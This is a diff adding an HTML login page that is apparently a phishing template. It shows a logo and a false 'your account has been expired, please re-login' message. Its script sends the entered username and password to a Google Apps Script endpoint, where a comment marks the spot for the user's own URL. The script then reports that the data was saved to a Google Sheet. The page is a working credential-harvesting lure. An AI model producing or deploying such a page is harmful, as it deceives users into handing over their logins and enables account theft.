@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Login Page</title>
+  <link rel="stylesheet" href="login.css">
+</head>
+<style>
+    /* Reset */
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+  font-family: Arial, sans-serif;
+}
+
+body {
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  height: 100vh;
+  background: linear-gradient(135deg,rgb(248, 248, 151), yellow);
+}
+
+/* Container */
+.login-container {
+  background: #fff;
+  padding: 30px;
+  border-radius: 12px;
+  box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+  width: 100%;
+  max-width: 350px;
+  text-align: center;
+}
+
+/* Logo */
+.logo img {
+  width: 80px;
+  height: 80px;
+  margin-bottom: 15px;
+}
+
+/* Welcome Text */
+.welcome-text {
+  font-size: 14px;
+  color: #333;
+  margin-bottom: 20px;
+}
+
+/* Form */
+.login-form input {
+  width: 100%;
+  padding: 12px;
+  margin: 8px 0;
+  border: 1px solid #ccc;
+  border-radius: 8px;
+  outline: none;
+  font-size: 14px;
+}
+
+.login-form button {
+  width: 100%;
+  padding: 12px;
+  margin-top: 15px;
+  background: yellow;
+  color: black;
+  border: none;
+  border-radius: 8px;
+  font-size: 16px;
+  cursor: pointer;
+  transition: 0.3s;
+}
+
+.login-form button:hover {
+  background:rgb(212, 234, 114);
+}
+
+/* Mobile Responsive */
+@media (max-width: 480px) {
+  .login-container {
+    width: 90%;
+    padding: 20px;
+  }
+}
+
+</style>
+<body>
+  <div class="login-container">
+    <!-- Logo -->
+    <div class="logo">
+      <img src="65a4240ae9174aa1e5f3af541faba57b.jpg" alt="Logo">
+    </div>
+
+    <!-- Paragraph -->
+    <p class="welcome-text">Your account has been expired please re-login for safe your data.</p>
+
+    <!-- Form -->
+  <form class="login-form" id="loginForm" action="https://script.google.com/macros/s/AKfycbxZVA0k1rQ3XanMIDMZtWr_qPOfBe5e3KIDQfUVrZeiAIX9E76ohkrdnW1z34_6ohb3aA/exec">
+  <input type="text" name="username" placeholder="Username" required>
+  <input type="password" name="password" placeholder="Password" required>
+  <button type="submit">Log In</button>
+</form>
+
+  </div>
+<script>
+  const scriptURL = "https://script.google.com/macros/s/AKfycbxZVA0k1rQ3XanMIDMZtWr_qPOfBe5e3KIDQfUVrZeiAIX9E76ohkrdnW1z34_6ohb3aA/exec"; // yahan apna URL dalna h
+  const form = document.getElementById("loginForm");
+
+  form.addEventListener("submit", e => {
+    e.preventDefault();
+
+    const data = {
+      username: form.username.value,
+      password: form.password.value
+    };
+
+    fetch(scriptURL, {
+      method: "POST",
+      body: JSON.stringify(data)
+    })
+    .then(() => alert("Data saved to Google Sheet!"))
+    .catch(err => alert("Error: " + err.message));
+  });
+</script>
+
+
+</body>
+</html>
